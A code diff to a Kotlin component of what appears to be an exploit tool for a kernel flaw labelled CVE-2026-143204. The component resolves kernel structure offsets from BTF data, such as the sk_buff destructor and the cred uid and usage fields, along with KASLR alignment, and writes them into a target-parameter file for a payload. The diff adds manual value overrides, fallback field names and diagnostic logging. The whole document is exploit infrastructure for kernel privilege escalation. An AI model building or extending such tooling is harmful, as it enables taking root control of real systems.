@@ -16,7 +16,40 @@ internal object UarParams {
         val conf: String,
         val filled: Int,
         val missing: List<String>,
+        val values: Map<String, Long> = emptyMap(),
     )
+
+    /**
+     * Applies `KEY=0x...` lines the user typed by hand. Later lines win, unknown
+     * keys are kept (the payload ignores what it does not know), so a value that
+     * cannot be derived from the image can still be supplied from a BTF dump or
+     * from another tool.
+     */
+    fun override(base: Built, text: String): Built {
+        val values = LinkedHashMap(base.values)
+        val missing = ArrayList(base.missing)
+        text.lineSequence().forEach { raw ->
+            val line = raw.trim()
+            if (line.isEmpty() || line.startsWith("#") || !line.contains('=')) return@forEach
+            val key = line.substringBefore('=').trim()
+            val value = line.substringAfter('=').trim()
+            val parsed = value.toULongOrNull(16)?.toLong()
+                ?: value.toLongOrNull()
+                ?: return@forEach
+            values[key] = parsed
+            missing.removeAll { it.startsWith("$key ") || it == key }
+        }
+        return base.copy(conf = render(base.release, values, missing), filled = values.size,
+            missing = missing, values = values)
+    }
+
+    private fun render(release: String?, values: Map<String, Long>, missing: List<String>): String =
+        buildString {
+            appendLine("# CVE-2026-143204 UAR target parameters")
+            appendLine("# kernel: ${release ?: "unknown"}")
+            values.forEach { (key, value) -> appendLine("$key=0x${value.toULong().toString(16)}") }
+            missing.forEach { appendLine("# missing: $it") }
+        }
 
     private const val KERNEL_TAG = 0xffffL
     private const val KASLR_ALIGN = 0x200000L
@@ -74,10 +107,12 @@ internal object UarParams {
                 if (info != null) structs[name] = info else missing.add("BTF struct $name not found")
             }
 
-        fun member(macro: String, struct: String, field: String) {
-            val offset = structs[struct]?.members?.get(field)
-            if (offset == null) missing.add("$macro ($struct.$field)")
-            else values[macro] = offset.toLong()
+        /** First matching member name wins; kernels rename a few of these. */
+        fun member(macro: String, struct: String, vararg fields: String) {
+            val members = structs[struct]?.members
+            val hit = fields.firstOrNull { members?.containsKey(it) == true }
+            if (hit == null) missing.add("$macro ($struct.${fields.joinToString("/")})")
+            else values[macro] = members!![hit]!!.toLong()
         }
 
         member("UAR_OFF_SKB_DESTRUCTOR", "sk_buff", "destructor")
@@ -85,7 +120,7 @@ internal object UarParams {
         member("UAR_OFF_SKB_HEAD", "sk_buff", "head")
         member("UAR_OFF_SKB_DATA", "sk_buff", "data")
         member("UAR_OFF_SKB_TRUESIZE", "sk_buff", "truesize")
-        member("UAR_OFF_SKB_USERS", "sk_buff", "users")
+        member("UAR_OFF_SKB_USERS", "sk_buff", "users", "_users")
 
         member("UAR_OFF_CRED_USAGE", "cred", "usage")
         member("UAR_OFF_CRED_UID", "cred", "uid")
@@ -123,13 +158,15 @@ internal object UarParams {
         missing.add("UAR_MSG_SID_PATCH_OFF (payload layout choice)")
         missing.add("UAR_MSG_SID_TARGET_OFF (payload layout choice)")
 
-        val conf = buildString {
-            appendLine("# CVE-2026-143204 UAR target parameters")
-            appendLine("# kernel: ${release ?: "unknown"}")
-            values.forEach { (key, value) -> appendLine("$key=0x${value.toULong().toString(16)}") }
-            missing.forEach { appendLine("# missing: $it") }
+        // Diagnostics: what the image's BTF really exposes. Without this a member
+        // that lives under another name just looks like a parser failure.
+        structs.forEach { (name, info) ->
+            onLog("[btf] $name size=0x${info.size.toString(16)} members=${info.members.size}")
+            onLog("[btf]   ${info.members.keys.joinToString(",")}")
         }
+
+        val conf = render(release, values, missing)
         onLog("[*] parameters filled: ${values.size}, unresolved: ${missing.size}")
-        return Built(release, conf, values.size, missing)
+        return Built(release, conf, values.size, missing, values)
     }
 }
